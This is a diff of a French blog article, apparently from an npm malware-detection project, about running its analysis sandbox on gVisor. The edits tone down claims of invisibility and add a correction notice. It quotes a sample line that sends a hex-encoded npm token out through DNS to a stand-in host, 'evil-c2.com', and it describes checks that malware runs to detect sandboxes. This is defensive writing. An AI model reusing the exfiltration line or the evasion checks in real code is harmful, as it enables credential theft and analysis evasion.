@@ -3,17 +3,17 @@
 <head>
   <meta charset="utf-8">
   <meta name="viewport" content="width=device-width, initial-scale=1">
-  <title>gVisor : le kernel qui rend la sandbox invisible - MUAD'DIB</title>
-  <meta name="description" content="Comment gVisor intercepte les syscalls au niveau kernel pour que les malwares ne détectent plus la sandbox.">
+  <title>gVisor : une sandbox plus difficile à repérer - MUAD'DIB</title>
+  <meta name="description" content="Comment gVisor intercepte les syscalls au niveau kernel pour rendre la sandbox plus difficile à repérer.">
 
   <!-- Open Graph -->
   <meta property="og:type" content="article">
-  <meta property="og:title" content="gVisor : le kernel qui rend la sandbox invisible">
-  <meta property="og:description" content="Comment gVisor intercepte les syscalls au niveau kernel pour que les malwares ne détectent plus la sandbox.">
-  <meta property="og:image" content="../img/og-default.png">
+  <meta property="og:title" content="gVisor : une sandbox plus difficile à repérer">
+  <meta property="og:description" content="Comment gVisor intercepte les syscalls au niveau kernel pour rendre la sandbox plus difficile à repérer.">
+  <meta property="og:image" content="https://dnszlsk.github.io/muad-dib/img/og-default.png">
   <meta property="og:site_name" content="MUAD'DIB">
   <meta name="twitter:card" content="summary_large_image">
-  <meta name="twitter:image" content="../img/og-default.png">
+  <meta name="twitter:image" content="https://dnszlsk.github.io/muad-dib/img/og-default.png">
   <link rel="stylesheet" href="../style.css">
   <link rel="stylesheet" href="../vendor/github-dark.min.css">
   <script src="../vendor/highlight.min.js"></script>
@@ -34,7 +34,7 @@
 
   <article>
     <div class="article-meta">
-      <h1>gVisor : le kernel qui rend la sandbox invisible</h1>
+      <h1>gVisor : une sandbox plus difficile à repérer</h1>
       <span class="date">2026-03-31</span>
       <div class="tags">
         <span class="tag">sandbox</span>
@@ -46,7 +46,11 @@
 
     <div class="article-content">
 
-      <p>Les malwares npm détectent Docker. Tous. En 2026, c'est la première chose qu'ils font avant d'exécuter le payload.</p>
+      <div class="update-notice">
+        <strong>Mise à jour du 31 décembre 2026 :</strong> j'avais écrit que la sandbox était invisible et qu'elle capturait tout, et les deux étaient faux. Dès juin, <a href="longzy-dprk-muaddib-evasion.html">un malware cherchait un nom propre à cette sandbox</a>. Et en novembre, on a découvert que notre programme attendait un format de traces que gVisor ne produit pas, donc il n'y trouvait rien et le paquet passait pour propre. C'est réparé dans la version 2.12.5, et j'ai corrigé les phrases fausses.
+      </div>
+
+      <p>Des malwares npm cherchent à détecter Docker avant d'exécuter leur payload.</p>
 
       <p>Trois techniques, toutes triviales :</p>
 
@@ -74,12 +78,12 @@ if (tracerPid && tracerPid[1] !== '0') process.exit(0);</code></pre>
       <p>Concrètement :</p>
 
       <ul>
-        <li><code>/.dockerenv</code> n'existe pas. Le filesystem est géré par gVisor.</li>
+        <li><code>/.dockerenv</code> est supprimé par le script de la sandbox avant l'analyse. Ce n'est pas un effet de gVisor.</li>
         <li><code>/proc/1/cgroup</code> ne contient pas "docker". gVisor simule son propre <code>/proc</code>.</li>
         <li><code>TracerPid</code> est toujours 0. gVisor capture les syscalls au niveau kernel, pas via ptrace.</li>
       </ul>
 
-      <p>Le malware voit un Linux normal. Il exécute le payload. La sandbox capture tout.</p>
+      <p>Ces trois vérifications ne suffisent plus à reconnaître la sandbox, mais un malware peut en essayer d'autres.</p>
 
       <h2>--strace natif</h2>
 
@@ -105,7 +109,7 @@ sudo systemctl reload docker</code></pre>
 
       <p>gVisor intercepte aussi le trafic réseau au niveau kernel. Le flag <code>--log-packets</code> enregistre chaque paquet TCP/UDP sans que le processus puisse le détecter.</p>
 
-      <p>Combiné avec la network blacklist (28 domaines safe, 24 domaines exfil connus, 7 patterns OAST), ça donne une visibilité complète sur les communications réseau du package. Le malware ne peut ni détecter le monitoring, ni exfiltrer vers un domaine blacklisté sans déclencher une alerte CRITICAL.</p>
+      <p>Combiné avec la network blacklist (28 domaines safe, 24 domaines exfil connus, 7 patterns OAST), l'objectif est de voir les communications réseau du package et d'alerter sur les domaines d'exfiltration connus.</p>
 
       <h2>Honey tokens DNS</h2>
 
@@ -115,15 +119,15 @@ sudo systemctl reload docker</code></pre>
 const encoded = Buffer.from(npmToken).toString('hex');
 dns.resolve(`${encoded}.evil-c2.com`);</code></pre>
 
-      <p>Le honey token DNS injecté dans le sandbox est un marqueur connu. Si ce marqueur apparaît en hex, base64, ou base64url dans un sous-domaine DNS, c'est une exfiltration confirmée. CRITICAL, zéro faux positif.</p>
+      <p>Le honey token DNS injecté dans le sandbox est un marqueur connu. Si ce marqueur apparaît en hex, base64, ou base64url dans un sous-domaine DNS, c'est un signe très fort d'exfiltration, classé CRITICAL.</p>
 
       <h2>En production</h2>
 
       <p>gVisor est gardé derrière <code>MUADDIB_SANDBOX_RUNTIME=gvisor</code>. Si <code>runsc</code> n'est pas installé, le monitor utilise Docker standard. Pas de régression, pas de dépendance dure.</p>
 
-      <p>Le parser gVisor (<code>gvisor-parser.js</code>) transforme les logs strace et network en findings exploitables par le pipeline de scoring existant. Mêmes types, mêmes sévérités, même webhook.</p>
+      <p>Le parser gVisor (<code>gvisor-parser.js</code>) doit transformer les logs strace et network en findings exploitables par le pipeline de scoring existant. Mêmes types, mêmes sévérités, même webhook.</p>
 
-      <p>Résultat : les 19 types de menaces high-confidence, les canary tokens, la network blacklist, et le honey token DNS fonctionnent tous dans un environnement que le malware ne peut pas distinguer d'une machine de développeur.</p>
+      <p>L'objectif : garder les mêmes détections dans un environnement plus difficile à distinguer d'une machine de développeur.</p>
 
       <h2>Le bilan</h2>
 
@@ -132,7 +136,7 @@ dns.resolve(`${encoded}.evil-c2.com`);</code></pre>
           <tr><th>Évasion</th><th>Docker standard</th><th>gVisor</th></tr>
         </thead>
         <tbody>
-          <tr><td><code>/.dockerenv</code></td><td>Détectable</td><td>Invisible</td></tr>
+          <tr><td><code>/.dockerenv</code></td><td>Détectable</td><td>Supprimé par le script</td></tr>
           <tr><td><code>/proc/1/cgroup</code></td><td>Détectable</td><td>Invisible</td></tr>
           <tr><td><code>TracerPid</code></td><td>Détectable (strace)</td><td>Invisible (natif)</td></tr>
           <tr><td>Outils externes</td><td>strace, Tracee</td><td>Aucun</td></tr>
@@ -140,7 +144,7 @@ dns.resolve(`${encoded}.evil-c2.com`);</code></pre>
         </tbody>
       </table>
 
-      <p>Un binaire. Pas de config. Pas de dépendance. Le malware pense qu'il s'exécute sur une vraie machine. Il exécute le payload. On capture tout.</p>
+      <p>gVisor bloque ces vérifications simples, mais il ne rend pas la sandbox invisible.</p>
 
     </div>
   </article>
